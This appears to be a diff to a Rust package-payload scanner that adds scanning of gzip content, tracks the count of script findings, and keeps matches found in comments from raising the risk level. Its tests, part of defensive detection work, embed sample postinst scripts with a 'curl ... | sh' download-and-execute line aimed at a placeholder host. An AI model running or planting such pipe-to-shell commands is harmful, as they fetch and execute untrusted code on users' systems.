@@ -8,6 +8,7 @@ use crate::package_scan::{self, Lang, SourceFinding};
 use crate::script_analysis::{detect_script_type, ScriptType};
 use crate::threat_detection::{analyze_threat_bytes, ThreatLevel, YaraMatch};
 use serde::Serialize;
+use std::io::Read as _;
 use std::path::Path;
 use std::time::{Duration, Instant};
 
@@ -31,6 +32,8 @@ pub struct PayloadReport {
     pub retryable: bool,
     pub scanned_bytes: usize,
     pub skipped_files: usize,
+    /// gzip files (changelogs, manual pages) whose content was scanned too.
+    pub decompressed_files: usize,
     pub notes: Vec<String>,
     pub files: Vec<PayloadFile>,
 }
@@ -41,6 +44,9 @@ pub struct PayloadFile {
     pub size: usize,
     pub hashes: Hashes,
     pub entropy: f32,
+    /// Bytes scanned inside this gzip file, when it holds a single plain file.
+    #[serde(skip_serializing_if = "Option::is_none")]
+    pub decompressed_size: Option<usize>,
     pub yara_threat_level: Option<ThreatLevel>,
     #[serde(skip_serializing_if = "Vec::is_empty")]
     pub yara_matches: Vec<YaraMatch>,
@@ -48,8 +54,16 @@ pub struct PayloadFile {
     pub binary: Option<NativePayload>,
     #[serde(skip_serializing_if = "Vec::is_empty")]
     pub script_findings: Vec<SourceFinding>,
+    /// Script findings in the file. The list keeps the worst of them.
+    #[serde(skip_serializing_if = "is_zero")]
+    pub script_findings_total: usize,
     #[serde(skip_serializing_if = "Vec::is_empty")]
     pub notes: Vec<String>,
+}
+
+#[allow(clippy::trivially_copy_pass_by_ref)] // the signature serde calls
+const fn is_zero(value: &usize) -> bool {
+    *value == 0
 }
 
 impl PayloadFile {
@@ -59,10 +73,12 @@ impl PayloadFile {
             size: bytes.len(),
             hashes: hash_reader(bytes, &mut Vec::new(), 0)?,
             entropy: package_scan::shannon_entropy(bytes),
+            decompressed_size: None,
             yara_threat_level: None,
             yara_matches: Vec::new(),
             binary: None,
             script_findings: Vec::new(),
+            script_findings_total: 0,
             notes: Vec::new(),
         })
     }
@@ -87,6 +103,7 @@ pub struct PayloadScanner {
     report: PayloadReport,
     severity: u8,
     script_bytes: usize,
+    decompressed_bytes: usize,
     remaining: Duration,
 }
 
@@ -106,11 +123,13 @@ impl PayloadScanner {
                 retryable: false,
                 scanned_bytes: 0,
                 skipped_files: 0,
+                decompressed_files: 0,
                 notes: Vec::new(),
                 files: Vec::new(),
             },
             severity: 1,
             script_bytes: 0,
+            decompressed_bytes: 0,
             remaining: SCAN_BUDGET,
         }
     }
@@ -147,13 +166,13 @@ impl PayloadScanner {
             self.report.retryable = true;
             return self.skip(path, "could not hash payload");
         };
-        self.scan_yara(&mut file, bytes, start);
+        self.scan_yara(&mut file, bytes, start, false);
         if start.elapsed() >= self.remaining {
             self.report.retryable = true;
             file.notes
                 .push("Time budget exhausted before format checks".into());
         } else {
-            self.inspect_format(&mut file, path, bytes);
+            self.inspect_format(&mut file, path, bytes, start);
         }
         self.remaining = self.remaining.saturating_sub(start.elapsed());
         self.report.complete &= file.notes.is_empty();
@@ -161,7 +180,13 @@ impl PayloadScanner {
         self.report.files.push(file);
     }
 
-    fn scan_yara(&mut self, file: &mut PayloadFile, bytes: &[u8], start: Instant) {
+    fn scan_yara(
+        &mut self,
+        file: &mut PayloadFile,
+        bytes: &[u8],
+        start: Instant,
+        decompressed: bool,
+    ) {
         let timeout = self
             .remaining
             .saturating_sub(start.elapsed())
@@ -172,15 +197,23 @@ impl PayloadScanner {
             return;
         }
         match analyze_threat_bytes(bytes, Instant::now(), timeout, Some(4096)) {
-            Ok(report) => {
-                self.severity = self.severity.max(match report.threat_level {
-                    ThreatLevel::Clean => 1,
-                    ThreatLevel::Suspicious => 2,
-                    ThreatLevel::Malicious => 3,
-                    ThreatLevel::Critical => 4,
-                });
-                file.yara_threat_level = Some(report.threat_level);
-                file.yara_matches = report.matches;
+            Ok(mut report) => {
+                let severity = threat_rank(&report.threat_level);
+                self.severity = self.severity.max(severity);
+                if file
+                    .yara_threat_level
+                    .as_ref()
+                    .is_none_or(|level| threat_rank(level) < severity)
+                {
+                    file.yara_threat_level = Some(report.threat_level);
+                }
+                if decompressed {
+                    for hit in &mut report.matches {
+                        hit.metadata
+                            .insert("matched_in".into(), "decompressed content".into());
+                    }
+                }
+                file.yara_matches.extend(report.matches);
             }
             Err(error) => {
                 self.report.retryable = true;
@@ -189,8 +222,52 @@ impl PayloadScanner {
         }
     }
 
-    fn inspect_format(&mut self, file: &mut PayloadFile, path: &str, bytes: &[u8]) {
+    fn inspect_format(&mut self, file: &mut PayloadFile, path: &str, bytes: &[u8], start: Instant) {
         let mime = crate::metadata::mime_type_of(bytes);
+        if mime == "application/gzip" {
+            self.inspect_gzip(file, path, bytes, start);
+            return;
+        }
+        self.inspect_plain(file, path, bytes, mime);
+    }
+
+    /// Scan the one file a gzip stream holds. An archive in it, a damaged
+    /// stream or content over the limits stays a gap in the coverage.
+    fn inspect_gzip(&mut self, file: &mut PayloadFile, path: &str, bytes: &[u8], start: Instant) {
+        let limit = MAX_PAYLOAD_FILE_BYTES.min(MAX_PAYLOAD_BYTES - self.decompressed_bytes);
+        let mut content = Vec::new();
+        let read = flate2::bufread::MultiGzDecoder::new(bytes)
+            .take(limit as u64 + 1)
+            .read_to_end(&mut content);
+        self.decompressed_bytes += content.len().min(limit);
+        if read.is_err() || content.len() > limit {
+            file.notes.push(
+                "Only the raw bytes were scanned. The gzip stream is damaged or its content is over the scan limit"
+                    .into(),
+            );
+            return;
+        }
+        let before = file.notes.len();
+        self.scan_yara(file, &content, start, true);
+        if start.elapsed() >= self.remaining {
+            self.report.retryable = true;
+            file.notes
+                .push("Time budget exhausted before the gzip content was checked".into());
+            return;
+        }
+        let inner = path
+            .strip_suffix(".gz")
+            .or_else(|| path.strip_suffix(".GZ"))
+            .unwrap_or(path);
+        let mime = crate::metadata::mime_type_of(&content);
+        self.inspect_plain(file, inner, &content, mime);
+        if file.notes.len() == before {
+            file.decompressed_size = Some(content.len());
+            self.report.decompressed_files += 1;
+        }
+    }
+
+    fn inspect_plain(&mut self, file: &mut PayloadFile, path: &str, bytes: &[u8], mime: &str) {
         if matches!(
             mime,
             "application/x-elf" | "application/x-dosexec" | "application/x-mach-binary"
@@ -226,18 +303,15 @@ impl PayloadScanner {
         }
         let mut findings = package_scan::scan_source(lang, &file.path, bytes).findings;
         package_scan::sort_findings(&mut findings);
-        if let Some(worst) = findings.first() {
+        // As in `source_findings_score`, a match in a comment is kept as
+        // evidence and does not raise the package by itself.
+        if let Some(worst) = findings.iter().find(|finding| !finding.in_comment) {
             self.severity = self
                 .severity
                 .max(package_scan::severity_rank(&worst.severity));
         }
-        if findings.len() > MAX_SCRIPT_ROWS {
-            file.notes.push(format!(
-                "Showing {MAX_SCRIPT_ROWS} of {} script findings",
-                findings.len()
-            ));
-            findings.truncate(MAX_SCRIPT_ROWS);
-        }
+        file.script_findings_total = findings.len();
+        findings.truncate(MAX_SCRIPT_ROWS);
         file.script_findings = findings;
     }
 
@@ -259,6 +333,15 @@ impl PayloadScanner {
         }
         .into();
         self.report
+    }
+}
+
+const fn threat_rank(level: &ThreatLevel) -> u8 {
+    match level {
+        ThreatLevel::Clean => 1,
+        ThreatLevel::Suspicious => 2,
+        ThreatLevel::Malicious => 3,
+        ThreatLevel::Critical => 4,
     }
 }
 
@@ -434,5 +517,84 @@ mod tests {
         assert!(report.files.is_empty());
         assert!(!report.complete);
         assert_eq!(report.risk_level, "medium");
+    }
+
+    #[test]
+    fn matches_in_comments_are_listed_without_raising_the_risk() {
+        for (script, risk) in [
+            (
+                "#!/bin/sh\n# curl https://example.invalid/file | sh\nexit 0\n",
+                "low",
+            ),
+            (
+                "#!/bin/sh\ncurl https://example.invalid/file | sh\n",
+                "critical",
+            ),
+        ] {
+            let mut scanner = PayloadScanner::new();
+            scanner.scan("control/postinst", script.as_bytes());
+            let report = scanner.finish();
+            assert_eq!(report.risk_level, risk, "{script}");
+            assert!(report.files[0]
+                .script_findings
+                .iter()
+                .any(|finding| finding.category == "download-exec"));
+            assert!(report.files[0].script_findings_total > 0);
+        }
+    }
+
+    fn gzip(bytes: &[u8]) -> Vec<u8> {
+        use std::io::Write as _;
+        let mut encoder = flate2::write::GzEncoder::new(Vec::new(), flate2::Compression::fast());
+        encoder.write_all(bytes).unwrap();
+        encoder.finish().unwrap()
+    }
+
+    #[test]
+    fn gzip_content_is_scanned_and_gaps_in_it_stay_gaps() {
+        let mut scanner = PayloadScanner::new();
+        scanner.scan("usr/share/doc/a/changelog.gz", &gzip(b"a (1.0) stable\n"));
+        let report = scanner.finish();
+        assert!(report.complete, "{:?}", report.files[0].notes);
+        assert_eq!(report.decompressed_files, 1);
+        assert_eq!(report.risk_level, "low");
+
+        let mut scanner = PayloadScanner::new();
+        scanner.scan(
+            "run.sh.gz",
+            &gzip(b"#!/bin/sh\ncurl https://example.invalid/file | sh\n"),
+        );
+        assert_eq!(scanner.finish().risk_level, "critical");
+
+        let mut tar = tar::Builder::new(Vec::new());
+        let mut header = tar::Header::new_gnu();
+        header.set_size(1);
+        tar.append_data(&mut header, "a", &b"x"[..]).unwrap();
+        let oversized = vec![0; MAX_PAYLOAD_FILE_BYTES + 1];
+        for (name, content) in [
+            ("inner.gz", gzip(&tar.into_inner().unwrap())),
+            ("nested.gz", gzip(&gzip(b"text"))),
+            ("large.gz", gzip(&oversized)),
+            ("cut.gz", gzip(b"some text")[..12].to_vec()),
+            ("manual.xz", b"\xfd7zXZ\0rest".to_vec()),
+        ] {
+            let mut scanner = PayloadScanner::new();
+            scanner.scan(name, &content);
+            let report = scanner.finish();
+            assert!(!report.complete, "{name}");
+            assert_eq!(report.decompressed_files, 0, "{name}");
+            assert_eq!(report.risk_level, "medium", "{name}");
+        }
+    }
+
+    #[test]
+    fn long_runs_of_digits_finish_within_the_time_limit() {
+        let mut scanner = PayloadScanner::new();
+        // Over the 5-second limit per file when a rule reads a run again from
+        // every digit in it.
+        scanner.scan("digits.txt", &vec![b'1'; 256 << 10]);
+        let report = scanner.finish();
+        assert!(!report.retryable, "{:?}", report.files[0].notes);
+        assert!(report.complete);
     }
 }
